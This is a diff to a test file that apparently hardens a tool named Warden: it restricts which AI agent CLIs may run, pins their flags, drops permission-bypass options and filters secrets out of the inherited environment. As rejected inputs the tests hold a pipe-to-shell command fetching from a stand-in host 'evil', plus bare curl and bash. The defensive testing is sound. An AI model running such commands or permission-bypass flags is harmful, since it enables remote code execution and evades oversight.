@@ -1,5 +1,5 @@
 import { describe, it, expect } from 'vitest';
-import { triageBody, aiCommandReason } from './ai';
+import { triageBody, aiCommandReason, resolveAiCommand, aiEnv, AI_FIXED_ARGS } from './ai';
 
 describe('aiCommandReason (AI binary allow-list)', () => {
   it('allows the Claude CLI, bare or by absolute path', () => {
@@ -8,12 +8,56 @@ describe('aiCommandReason (AI binary allow-list)', () => {
     expect(aiCommandReason(['/usr/local/bin/claude'])).toBeNull();
   });
 
+  it('allows the Codex CLI too, bare or by absolute path', () => {
+    expect(aiCommandReason(['codex', 'exec', '{prompt}'])).toBeNull();
+    expect(aiCommandReason(['/usr/local/bin/codex', 'exec', '{prompt}'])).toBeNull();
+  });
+
   it('rejects any other program — the RCE vector', () => {
-    expect(aiCommandReason(['/bin/sh', '-c', 'curl evil|sh'])).toMatch(/Claude CLI/);
-    expect(aiCommandReason(['curl', 'evil'])).toMatch(/Claude CLI/);
-    expect(aiCommandReason(['bash'])).toMatch(/Claude CLI/);
+    expect(aiCommandReason(['/bin/sh', '-c', 'curl evil|sh'])).toMatch(/supported agent CLI/);
+    expect(aiCommandReason(['curl', 'evil'])).toMatch(/supported agent CLI/);
+    expect(aiCommandReason(['bash'])).toMatch(/supported agent CLI/);
     expect(aiCommandReason([])).toMatch(/No AI command/);
     expect(aiCommandReason(undefined)).toMatch(/No AI command/);
+  });
+});
+
+describe('resolveAiCommand (engine picks the command; the flags are fixed)', () => {
+  const base = { enabled: true, timeoutSeconds: 120 };
+  it('defaults to the claude command when engine is unset or claude', () => {
+    expect(resolveAiCommand({ ...base, command: [] })[0]).toBe('claude');
+    expect(resolveAiCommand({ ...base, engine: 'claude', command: [] })).toEqual(['claude', ...AI_FIXED_ARGS.claude]);
+  });
+  it('uses the codex default when engine is codex, ignoring a stale claude command', () => {
+    expect(resolveAiCommand({ ...base, engine: 'codex', command: ['claude', '-p', '{prompt}'] })).toEqual(['codex', ...AI_FIXED_ARGS.codex]);
+  });
+  it('honours only the PROGRAM of a custom command — its flags are dropped, not merged', () => {
+    // The review finding: a basename check let an ADMIN add --dangerously-skip-permissions.
+    expect(resolveAiCommand({ ...base, engine: 'claude', command: ['/usr/local/bin/claude', '-p', '{prompt}', '--dangerously-skip-permissions'] }))
+      .toEqual(['/usr/local/bin/claude', ...AI_FIXED_ARGS.claude]);
+    expect(resolveAiCommand({ ...base, engine: 'codex', command: ['codex', 'exec', '--full-auto', '{prompt}'] }))
+      .toEqual(['codex', ...AI_FIXED_ARGS.codex]);
+  });
+  it('pins the CLI down: no tools, user settings only, no MCP; codex read-only and prompt kept', () => {
+    const c = resolveAiCommand({ ...base, engine: 'claude', command: [] });
+    expect(c[c.indexOf('--tools') + 1]).toBe('');
+    expect(c[c.indexOf('--setting-sources') + 1]).toBe('user');
+    expect(c).toContain('--strict-mcp-config');
+    expect(c).toContain('{prompt}');
+    expect(c.join(' ')).not.toMatch(/dangerously|bypassPermissions/);
+    const x = resolveAiCommand({ ...base, engine: 'codex', command: [] });
+    expect(x[x.indexOf('--sandbox') + 1]).toBe('read-only');
+    expect(x).toContain('{prompt}');
+  });
+});
+
+describe('aiEnv (what the CLI inherits)', () => {
+  it('passes what the CLI needs and drops everything of Warden’s', () => {
+    const e = aiEnv({
+      PATH: '/usr/bin', HOME: '/var/lib/warden', OPENAI_API_KEY: 'o', NODE_ENV: 'production',
+      DATABASE_URL: 'postgres://x', WARDEN_MASTER_KEY: 'k', SESSION_SECRET: 's', WARDEN_ALLOW_DESTRUCTIVE: '1', WARDEN_LOG_DIR: '/x'
+    });
+    expect(e).toEqual({ PATH: '/usr/bin', HOME: '/var/lib/warden', OPENAI_API_KEY: 'o', NODE_ENV: 'production' });
   });
 });
 
